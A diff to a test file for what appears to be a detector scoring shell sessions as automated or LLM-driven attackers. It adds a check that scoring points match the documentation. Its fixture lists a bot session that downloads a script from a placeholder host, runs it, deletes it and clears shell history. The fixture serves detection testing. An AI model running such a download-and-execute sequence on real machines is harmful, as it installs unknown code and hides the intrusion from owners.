@@ -1,5 +1,6 @@
 import { describe, expect, it } from "vitest"
 import { findTechnique } from "@/lib/attack/catalogue"
+import { CONCEPTS } from "@/lib/docs/guide"
 import {
   automationOf, isComposed, LEVELS, MAX_INPUTS, MIN_COMMANDS, MIN_GAPS, PAUSE_MS, POINTS, promptIn, proseIn, readReport, readTiming, timingOf, type SignalId,
 } from "@/lib/threads/automation"
@@ -29,6 +30,11 @@ const AGENT = [
 ]
 const BOT = ["cd /tmp", "wget http://files.example.net/x.sh", "chmod 777 x.sh", "./x.sh", "rm -f x.sh", "history -c", "exit"]
 const PERSON_GAPS = [4, 31, 9, 72, 15, 3, 48]
+
+it("has the points the documentation gives", () => {
+  const { steady, fast, composed, prose, prompt, bait, promptBait, atlas } = POINTS
+  for (const text of CONCEPTS.find((c) => c.id === "llm-attackers")!.body[0]) expect(text.match(/\d+/g)!.map(Number)).toEqual([steady, fast, composed, prose, prompt, bait, promptBait, atlas])
+})
 
 describe("timing", () => {
   it("measures the median and the middle half", () => {
